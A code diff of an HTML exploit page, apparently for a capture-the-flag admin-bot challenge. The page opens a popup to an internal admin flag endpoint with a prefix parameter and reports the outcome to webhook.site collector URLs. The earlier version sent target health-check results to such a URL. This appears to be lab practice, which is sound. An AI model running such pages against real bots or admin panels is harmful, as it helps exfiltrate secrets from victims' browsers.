@@ -1,47 +1,62 @@
 
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Bot Test</title>
+  <title>Bot Navigation Test</title>
 </head>
 <body>
-<script>
-  const WEBHOOK =
-    "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
+  <h2>Admin Navigation Test</h2>
+  <pre id="log">Starting...</pre>
 
-  const TARGET = "http://3.111.13.29:34719";
+  <script>
+    const TARGET = "http://vault.test:8890/admin/flag?prefix=";
 
-  async function report(message) {
-    try {
-      await fetch(WEBHOOK, {
-        method: "POST",
-        mode: "no-cors",
-        body: message
-      });
-    } catch (e) {}
-  }
+    // 비교에 사용할 prefix
+    const PREFIX = "";
 
-  async function run() {
-    try {
-      const response = await fetch(
-        TARGET + "/healthz",
-        { mode: "cors" }
-      );
+    const log = document.getElementById("log");
 
-      await report(
-        "STATUS: " + response.status
-      );
-    } catch (e) {
-      await report(
-        "ERROR: " + e.name + " | " + e.message
-      );
+    function write(message) {
+      log.textContent += "\n" + message;
     }
 
-    document.title = "DONE";
-  }
+    async function report(message) {
+      try {
+        await fetch(
+          "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
+          {
+            method: "POST",
+            mode: "no-cors",
+            headers: {
+              "Content-Type": "text/plain"
+            },
+            body: message
+          }
+        );
+      } catch (e) {}
+    }
 
-  run();
-</script>
+    write("Opening admin endpoint...");
+
+    const popup = window.open(
+      TARGET + encodeURIComponent(PREFIX),
+      "_blank"
+    );
+
+    if (popup) {
+      write("Popup opened");
+      report("POPUP OPENED: " + TARGET + encodeURIComponent(PREFIX));
+    } else {
+      write("Popup blocked");
+      report("POPUP BLOCKED");
+    }
+
+    // 원래 방문 페이지는 DONE으로 바꿔 봇의 대기를 종료
+    setTimeout(() => {
+      document.title = "DONE";
+      write("Original page marked DONE");
+    }, 2000);
+  </script>
 </body>
 </html>
